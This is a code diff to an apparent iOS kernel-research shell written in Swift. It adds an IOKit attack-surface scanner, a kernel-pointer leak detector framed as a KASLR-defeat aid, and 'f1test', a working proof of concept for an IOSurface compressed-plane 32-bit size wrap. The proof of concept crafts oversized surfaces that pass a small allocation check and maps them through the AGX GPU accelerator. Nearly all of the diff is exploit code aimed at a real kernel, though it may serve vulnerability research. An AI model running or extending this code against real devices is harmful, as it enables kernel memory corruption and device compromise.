@@ -391,6 +391,10 @@ final class BuiltinShell: ShellLike {
           probe [NAME]      IOKit service reachability probe (§3.1 recon)
           probe -types N... sweep IOServiceOpen types 0-7 per service
           probe NAME TYPE   open one service at TYPE (hex or decimal)
+          svcscan [all] [CAP]
+                            walk the whole IOService plane and IOServiceOpen
+                            every node at types 0-7; definitive app-reachable
+                            kernel-service census ("all" also lists the classes)
           reg [NAME] [KEY]  IOKit registry dump for a matched service:
                             class, path and properties (IOUserClientClass,
                             IOUserClientEntitlements, provider, bundle id);
@@ -514,6 +518,13 @@ final class BuiltinShell: ShellLike {
                             every return code to the zeroed-content baseline, and
                             journals each iteration (cfuzz_journal.log) for crash
                             bisection. Reports drift vs baseline.
+          f1test [agx]      repro the IOSurface compressed-plane 32-bit wrap:
+                            create with raw sel0 XML (on one kept-open
+                            connection) + public IOSurfaceCreate (wrap vs
+                            no-wrap control); `agx` then builds an
+                            AGXAcceleratorG14P sel8 type-0x82 resource for both
+                            a live wrap surface and a plain control surface,
+                            and reports the GPU VA/span.
           sysctl NAME       read a sysctl value
           ksysfuzz start [MODE] [MAXN] [ITERS] [SEEDHEX]
                             on-device kernel-entry-surface fuzz campaign:
@@ -803,6 +814,7 @@ final class BuiltinShell: ShellLike {
         case "imfrace5b": out = cmdIMFRace5b(args: Array(parts.dropFirst()))
         case "fuzzsvc": out = cmdFuzzSvc(args: Array(parts.dropFirst()))
         case "cfuzz": out = cmdContentFuzz(args: Array(parts.dropFirst()))
+        case "svcscan": out = cmdSvcScan(args: Array(parts.dropFirst()))
         case "selsweep": out = cmdSelSweep(args: Array(parts.dropFirst()))
         case "jrace": out = cmdJRace(args: Array(parts.dropFirst()))
         case "bgrace": out = cmdBGRace(args: Array(parts.dropFirst()))
@@ -864,6 +876,7 @@ final class BuiltinShell: ShellLike {
         case "reuseprobe": out = cmdReuseProbe(args: Array(parts.dropFirst()))
         case "iosleak6": out = cmdIOSLeak6(args: Array(parts.dropFirst()))
         case "ios34": out = cmdIOS34(args: Array(parts.dropFirst()))
+        case "f1test": out = cmdF1Test(args: Array(parts.dropFirst()))
         case "selftest": out = cmdSelfTest()
         case "sysctl": out = cmdSysctl(args: Array(parts.dropFirst()))
         case "ksysfuzz": out = cmdKSysFuzz(args: Array(parts.dropFirst()))
@@ -1776,6 +1789,107 @@ final class BuiltinShell: ShellLike {
             out.append("  \(k) = \(full ? v : String(v.prefix(512)))")
         }
         return out.joined(separator: "\n") + "\n"
+    }
+
+    private func cmdSvcScan(args: [String]) -> String {
+        // Enumerate every node in the IOService plane and try IOServiceOpen on
+        // it, reporting which open and at which types. `probe NAME` and
+        // `reg NAME` can only reach a service whose *class* is NAME via
+        // IOServiceMatching, but a driver's user-client class is rarely
+        // published as its own service, so name matching under-reports the
+        // app-reachable set. Walking the live registry and opening each node
+        // shows the definitive surface a sandboxed app can drive.
+        let showAll = args.contains("all")
+        let cap = args.compactMap { Int($0) }.first ?? 20000
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "svcscan: dlopen IOKit failed (errno \(errno))\n"
+        }
+        defer { dlclose(kit) }
+        guard let fRoot = dlsym(kit, "IORegistryGetRootEntry"),
+              let fIter = dlsym(kit, "IORegistryEntryCreateIterator"),
+              let fNext = dlsym(kit, "IOIteratorNext"),
+              let fClass = dlsym(kit, "IOObjectGetClass"),
+              let fRel = dlsym(kit, "IOObjectRelease"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_") else {
+            return "svcscan: IOKit symbols missing via dlsym\n"
+        }
+        let getRoot = unsafeBitCast(fRoot, to: (@convention(c) (UInt32) -> UInt32).self)
+        let createIter = unsafeBitCast(fIter, to: (@convention(c)
+            (UInt32, UnsafePointer<CChar>, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let iterNext = unsafeBitCast(fNext, to: (@convention(c) (UInt32) -> UInt32).self)
+        let getClass = unsafeBitCast(fClass, to: (@convention(c)
+            (UInt32, UnsafeMutablePointer<CChar>?) -> Int32).self)
+        let objRel = unsafeBitCast(fRel, to: (@convention(c) (UInt32) -> Int32).self)
+        let ioOpen = unsafeBitCast(fOpen, to: (@convention(c)
+            (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+
+        let root = getRoot(0)
+        guard root != 0 else { return "svcscan: IORegistryGetRootEntry failed\n" }
+        var iter: UInt32 = 0
+        let ckr = "IOService".withCString { createIter(root, $0, 0x1, &iter) }
+        guard ckr == 0, iter != 0 else {
+            return "svcscan: IORegistryEntryCreateIterator kr=\(ckr)\n"
+        }
+        var seen = Set<String>()
+        var openable: [(String, [UInt32])] = []
+        var total = 0
+        // Walk first, release later. Releasing registry entries while
+        // kIORegistryIterateRecursively is still descending can truncate the
+        // iterator's internal recursion stack (observed: the walk returns 39
+        // nodes instead of ~2000), so collect the ports, then process them.
+        var ports: [UInt32] = []
+        var scanned = 0
+        var attempt = 0
+        repeat {
+            attempt += 1
+            ports.removeAll(keepingCapacity: true)
+            scanned = 0
+            _ = objRel(iter)
+            iter = 0
+            _ = "IOService".withCString { createIter(root, $0, 0x1, &iter) }
+            if iter == 0 { break }
+            while scanned < cap {
+                let e = iterNext(iter)
+                if e == 0 { break }
+                scanned += 1
+                ports.append(e)
+            }
+        } while scanned < 100 && attempt < 4
+        _ = objRel(iter)
+        for e in ports {
+            var cbuf = [CChar](repeating: 0, count: 256)
+            let ckr2 = cbuf.withUnsafeMutableBufferPointer { getClass(e, $0.baseAddress) }
+            let cname = ckr2 == 0 ? String(cString: cbuf) : "?"
+            total += 1
+            if seen.count < 4000 && !seen.contains(cname) {
+                seen.insert(cname)
+                var types: [UInt32] = []
+                for t in 0..<8 {
+                    var conn: UInt32 = 0
+                    if ioOpen(e, task, UInt32(t), &conn) == 0 {
+                        types.append(UInt32(t))
+                        _ = ioClose(conn)
+                    }
+                }
+                if !types.isEmpty { openable.append((cname, types)) }
+            }
+            _ = objRel(e)
+        }
+        _ = objRel(root)
+        var out = "svcscan: scanned \(total) nodes, \(seen.count) unique classes (attempts \(attempt))\n"
+        out += "OPENABLE (\(openable.count)):\n"
+        for (name, types) in openable.sorted(by: { $0.0 < $1.0 }) {
+            out += "  \(name)  types=[\(types.map { String($0) }.joined(separator: ","))]\n"
+        }
+        if showAll {
+            out += "all classes (\(seen.count)):\n"
+            for name in seen.sorted() { out += "  \(name)\n" }
+        }
+        return out
     }
 
     private func cmdProbe(args: [String]) -> String {
@@ -2926,6 +3040,27 @@ final class BuiltinShell: ShellLike {
                 }
             }
             lines.append(String(format: "  SYNC  sel %u -> 0x%08x", sel, UInt32(bitPattern: kr)))
+        }
+        // `hex` dumps the returned struct bytes and flags qwords that look like
+        // kernel pointers (0xffff…). A selector that copies an internal kernel
+        // struct to userspace and is not fully overwritten by the caller is an
+        // info-leak candidate (KASLR defeat), which is the read half of a kernel
+        // read/write primitive.
+        if callArgs.contains("hex") {
+            let n = min(structOut.count, Int(stoCnt))
+            var hexline = ""
+            for i in 0..<n { hexline += String(format: "%02x", structOut[i]) }
+            lines.append("  OUT[\(stoCnt)/\(structOut.count)] \(hexline)")
+            var ptrs: [String] = []
+            var k = 0
+            while k + 8 <= structOut.count {
+                let q = structOut.withUnsafeBytes { $0.loadUnaligned(fromByteOffset: k, as: UInt64.self) }
+                if (q & 0xffff000000000000) == 0xffff000000000000 {
+                    ptrs.append(String(format: "+0x%03x=%#llx", k, q))
+                }
+                k += 8
+            }
+            lines.append("  KPTR \(ptrs.count): \(ptrs.prefix(32).joined(separator: " "))")
         }
         lines.append("  0x0=success  0xe00002c2=BadArgument  0xe00002c7=Unsupported  0xe00002bc=Error/NotOpen")
         return lines.joined(separator: "\n") + "\n"
@@ -4668,6 +4803,265 @@ final class BuiltinShell: ShellLike {
             let hex = outBuf[row..<end].map { String(format: "%02x", $0) }.joined(separator: " ")
             lines.append(String(format: "    %03x: %@", row, hex))
         }
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// F1OOB on-device repro — the IOSurface compressed-plane 32-bit wrap.
+    ///
+    /// The kernel computes `(DataRegionBytesPerSlice + HeaderRegionBytesPerSlice)
+    /// * SliceCount` in 32 bits. With data=0x4000, header=0x40000000, slices=4 the
+    /// product is 0x100010000 and truncates to 0x10000, so a 4 GiB + 64 KiB
+    /// logical region passes a 0x10000 allocation check. 24A446 has this exact
+    /// sequence at 0xfffffff009c42e68 (and 27.2/27.3 carry it unchanged).
+    ///
+    /// Stage 1 (default): create through both the public IOSurfaceCreate path and
+    /// the raw IOSurfaceRoot sel0 XML path the PoC uses (normal, wrap, and a
+    /// no-wrap control), on ONE connection kept open. Stage 2 (`f1test agx`):
+    /// hand the still-live wrap surface and a plain control to AGXAcceleratorG14P
+    /// sel8 with resource type 0x82 and report the GPU VA/span. Keeping the
+    /// connection open is required: closing it releases the surface, and AGX then
+    /// reports "invalid IOSurface ID".
+    private func cmdF1Test(args: [String]) -> String {
+        let wantAGX = args.contains("agx")
+
+        func xml(headerPerSlice: UInt32, alloc: UInt32 = 0x10000,
+                 dataPerSlice: UInt32 = 0x4000, slices: UInt32 = 4) -> String {
+            return "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                + "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                + "<plist version=\"1.0\"><dict>"
+                + "<key>IOSurfaceWidth</key><integer>64</integer>"
+                + "<key>IOSurfaceHeight</key><integer>64</integer>"
+                + "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+                + "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+                + "<key>IOSurfaceAllocSize</key><integer>\(alloc)</integer>"
+                + "<key>IOSurfaceSliceCount</key><integer>\(slices)</integer>"
+                + "<key>IOSurfacePlaneInfo</key><array><dict>"
+                + "<key>IOSurfacePlaneWidth</key><integer>64</integer>"
+                + "<key>IOSurfacePlaneHeight</key><integer>64</integer>"
+                + "<key>IOSurfacePlaneBytesPerElement</key><integer>4</integer>"
+                + "<key>IOSurfacePlaneBytesPerRow</key><integer>512</integer>"
+                + "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
+                + "<key>IOSurfacePlaneCompressionType</key><integer>4</integer>"
+                + "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>\(dataPerSlice)</integer>"
+                + "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>\(headerPerSlice)</integer>"
+                + "<key>IOSurfacePlaneCompressedTileWidth</key><integer>32</integer>"
+                + "<key>IOSurfacePlaneCompressedTileHeight</key><integer>32</integer>"
+                + "<key>IOSurfacePlaneBytesPerCompressedTileHeader</key><integer>8</integer>"
+                + "<key>IOSurfacePlaneBytesPerTileData</key><integer>4096</integer>"
+                + "<key>IOSurfacePlaneWidthInCompressedTiles</key><integer>2</integer>"
+                + "<key>IOSurfacePlaneHeightInCompressedTiles</key><integer>2</integer>"
+                + "<key>IOSurfacePlaneBytesPerRowOfTileData</key><integer>8192</integer>"
+                + "<key>IOSurfacePlaneCompressedTileHeaderRegionOffset</key><integer>65536</integer>"
+                + "<key>IOSurfacePlaneCompressedTileDataRegionOffset</key><integer>0</integer>"
+                + "<key>IOSurfacePlaneBytesPerRowOfCompressedTileHeaderGroups</key><integer>0</integer>"
+                + "</dict></array></dict></plist>\n"
+        }
+
+        func plane(_ header: UInt32) -> [String: Any] {
+            return [
+                "IOSurfacePlaneWidth": 64,
+                "IOSurfacePlaneHeight": 64,
+                "IOSurfacePlaneBytesPerElement": 4,
+                "IOSurfacePlaneBytesPerRow": 512,
+                "IOSurfacePlaneSize": 0x10000,
+                "IOSurfacePlaneCompressionType": 4,
+                "IOSurfacePlaneDataRegionBytesPerSlice": 0x4000,
+                "IOSurfacePlaneHeaderRegionBytesPerSlice": header,
+                "IOSurfacePlaneCompressedTileWidth": 32,
+                "IOSurfacePlaneCompressedTileHeight": 32,
+                "IOSurfacePlaneBytesPerCompressedTileHeader": 8,
+                "IOSurfacePlaneBytesPerTileData": 4096,
+                "IOSurfacePlaneWidthInCompressedTiles": 2,
+                "IOSurfacePlaneHeightInCompressedTiles": 2,
+                "IOSurfacePlaneBytesPerRowOfTileData": 8192,
+                "IOSurfacePlaneCompressedTileHeaderRegionOffset": 65536,
+                "IOSurfacePlaneCompressedTileDataRegionOffset": 0,
+                "IOSurfacePlaneBytesPerRowOfCompressedTileHeaderGroups": 0,
+            ]
+        }
+
+        func surfaceProps(_ header: UInt32) -> [String: Any] {
+            return [
+                "IOSurfaceWidth": 64,
+                "IOSurfaceHeight": 64,
+                "IOSurfaceBytesPerElement": 4,
+                "IOSurfacePixelFormat": 1111970369,
+                "IOSurfaceAllocSize": 0x10000,
+                "IOSurfaceSliceCount": 4,
+                "IOSurfacePlaneInfo": [plane(header)],
+            ]
+        }
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "f1test: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "f1test: IOKit dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to: (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to: (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to: (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let callFn = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch("IOSurfaceRoot") else { return "f1test: IOSurfaceMatching failed\n" }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "f1test: IOSurfaceRoot not found\n" }
+
+        // One IOSurfaceRoot connection kept open for the whole test, exactly as
+        // the PoC does: create_surface() runs twice on the same conn and the
+        // conn stays open through the AGX call. Closing the connection tears the
+        // surfaces down, so any later lookup of the returned ID would fail.
+        var conn: UInt32 = 0
+        guard ioOpen(svc, task, 0, &conn) == 0, conn != 0 else {
+            return "f1test: IOSurfaceRoot open failed\n"
+        }
+        defer { _ = ioClose(conn) }
+
+        // Raw sel0 on that shared connection; it must NOT be closed here.
+        func rawCreate(_ x: String, tag: String, _ lines: inout [String]) -> UInt32 {
+            let bytes = Array(x.utf8) + [0]
+            var sc: UInt64 = 0
+            var out = [UInt8](repeating: 0, count: 0xc68)
+            var outSz = 0xc68
+            var soCnt: UInt32 = 0
+            let kr: Int32 = bytes.withUnsafeBytes { src -> Int32 in
+                out.withUnsafeMutableBytes { dst -> Int32 in
+                    callFn(conn, 0, &sc, 1, src.baseAddress!, bytes.count,
+                           nil, &soCnt, dst.baseAddress!, &outSz)
+                }
+            }
+            func rd32(_ off: Int) -> UInt32 {
+                guard off >= 0, off + 4 <= out.count else { return 0 }
+                return out.withUnsafeBytes { $0.loadUnaligned(fromByteOffset: off, as: UInt32.self) }
+            }
+            let id = rd32(0x18)
+            lines.append(String(format: "  raw sel0 %@: kr=0x%08x outSz=0x%x id=%u",
+                                tag, UInt32(bitPattern: kr), outSz, id))
+            if kr == 0 {
+                lines.append(String(format: "    sliceCount=0x%x headerPerSlice=0x%x dataPerSlice=0x%x planeSize=0x%x",
+                                    rd32(0x74), rd32(0x88 + 0x84), rd32(0x88 + 0x80), rd32(0x90)))
+            }
+            return kr == 0 ? id : 0
+        }
+
+        // The PoC's control surface: plain 64x64 BGRA, no plane info.
+        func xmlNormal() -> String {
+            return "<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
+                + "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" \"http://www.apple.com/DTDs/PropertyList-1.0.dtd\">\n"
+                + "<plist version=\"1.0\"><dict>"
+                + "<key>IOSurfaceWidth</key><integer>64</integer>"
+                + "<key>IOSurfaceHeight</key><integer>64</integer>"
+                + "<key>IOSurfaceBytesPerElement</key><integer>4</integer>"
+                + "<key>IOSurfacePixelFormat</key><integer>1111970369</integer>"
+                + "</dict></plist>\n"
+        }
+
+        var lines = ["f1test — IOSurface compressed-plane 32-bit wrap (PoC F1OOB)", "",
+                     "  wrap : header=0x40000000 data=0x4000 slices=4 alloc=0x10000 -> (h+d)*s = 0x100010000 -> 0x10000",
+                     "  ctrlw: header=0x4000     data=0x4000 slices=4 alloc=0x10000 -> 0x20000 (must be rejected)",
+                     "  normal: plain 64x64 BGRA, no plane info (AGX control)"]
+
+        // Public API path. Keep the accepted wrap ref alive for the whole
+        // function so its ID stays valid across the AGX call.
+        var publicRef: CFTypeRef?
+        var publicSid: UInt32 = 0
+        if let surfKit = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_LAZY),
+           let fCreate = dlsym(surfKit, "IOSurfaceCreate"),
+           let fGetID = dlsym(surfKit, "IOSurfaceGetID"),
+           let fGetAlloc = dlsym(surfKit, "IOSurfaceGetAllocSize") {
+            typealias CreateFn = @convention(c) (CFDictionary) -> Unmanaged<CFTypeRef>?
+            typealias GetIDFn = @convention(c) (CFTypeRef) -> UInt32
+            typealias GetAllocFn = @convention(c) (CFTypeRef) -> Int
+            let createFn = unsafeBitCast(fCreate, to: CreateFn.self)
+            let getIDFn = unsafeBitCast(fGetID, to: GetIDFn.self)
+            let getAllocFn = unsafeBitCast(fGetAlloc, to: GetAllocFn.self)
+            for (tag, header) in [("wrap", UInt32(0x40000000)), ("ctrl", UInt32(0x4000))] {
+                let props = surfaceProps(header) as CFDictionary
+                if let ref = createFn(props)?.takeRetainedValue() {
+                    let sid = getIDFn(ref)
+                    lines.append(String(format: "  IOSurfaceCreate %@: OK id=%u allocSize=0x%x",
+                                        tag, sid, getAllocFn(ref)))
+                    if tag == "wrap" { publicSid = sid; publicRef = ref }
+                } else {
+                    lines.append("  IOSurfaceCreate \(tag): returned NULL")
+                }
+            }
+            dlclose(surfKit)
+        } else {
+            lines.append("  IOSurfaceCreate: IOSurface dlsym missing")
+        }
+        _ = publicRef
+
+        // Raw sel0 XML path (what the PoC actually uses). The shared `conn`
+        // stays open, so every surface created here remains live.
+        let normalSid = rawCreate(xmlNormal(), tag: "normal", &lines)
+        let wrapSid = rawCreate(xml(headerPerSlice: 0x40000000), tag: "wrap", &lines)
+        let ctrlwSid = rawCreate(xml(headerPerSlice: 0x4000), tag: "ctrlw", &lines)
+
+        let sid = wrapSid != 0 ? wrapSid : publicSid
+        lines.append("  verdict: wrap \(wrapSid != 0 || publicSid != 0 ? "ACCEPTED" : "rejected")"
+                     + ", ctrlw rejected (\(ctrlwSid == 0 ? "yes" : "NO"))")
+
+        // Stage 2: AGX accelerator resource over the accepted surface, plus a
+        // plain-surface control. Both IDs are live (the conn above is open).
+        if wantAGX {
+            if let agxMatch = ioMatch("AGXAcceleratorG14P") {
+                let agxSvc = ioGet(0, agxMatch as UnsafeMutableRawPointer?)
+                var aconn: UInt32 = 0
+                let okr = ioOpen(agxSvc, task, 1, &aconn)
+                lines.append(String(format: "  AGX open(type=1) kr=0x%08x conn=0x%x",
+                                    UInt32(bitPattern: okr), aconn))
+                if okr == 0, aconn != 0 {
+                    defer { _ = ioClose(aconn) }
+                    func agxSel8(_ surfaceID: UInt32) -> (Int32, UInt64, UInt64) {
+                        var inBuf = [UInt8](repeating: 0, count: 0x100)
+                        func w32(_ v: UInt32, _ off: Int) {
+                            inBuf[off] = UInt8(v & 0xff)
+                            inBuf[off + 1] = UInt8((v >> 8) & 0xff)
+                            inBuf[off + 2] = UInt8((v >> 16) & 0xff)
+                            inBuf[off + 3] = UInt8((v >> 24) & 0xff)
+                        }
+                        w32(0x82, 0x00)      // resource type
+                        w32(0, 0x34)
+                        w32(surfaceID, 0x38) // IOSurface ID
+                        w32(0, 0x3c)
+                        var out = [UInt8](repeating: 0, count: 0x1000)
+                        var outSz = 0x1000
+                        let akr: Int32 = inBuf.withUnsafeBytes { src -> Int32 in
+                            out.withUnsafeMutableBytes { dst -> Int32 in
+                                callFn(aconn, 8, nil, 0, src.baseAddress!, 0x100,
+                                       nil, nil, dst.baseAddress!, &outSz)
+                            }
+                        }
+                        func rd64(_ off: Int) -> UInt64 {
+                            guard off + 8 <= out.count else { return 0 }
+                            return out.withUnsafeBytes { $0.loadUnaligned(fromByteOffset: off, as: UInt64.self) }
+                        }
+                        return (akr, rd64(0x00), rd64(0x28))
+                    }
+                    for (label, id) in [("normal", normalSid), ("wrap", sid)] where id != 0 {
+                        let (akr, ga, sp) = agxSel8(id)
+                        lines.append(String(format: "  AGX sel8(type=0x82,%@ sid=%u): kr=0x%08x gpuVA=0x%llx span=0x%llx",
+                                            label, id, UInt32(bitPattern: akr), ga, sp))
+                    }
+                }
+            } else {
+                lines.append("  AGX: IOServiceMatching failed")
+            }
+        }
+
         return lines.joined(separator: "\n") + "\n"
     }
 
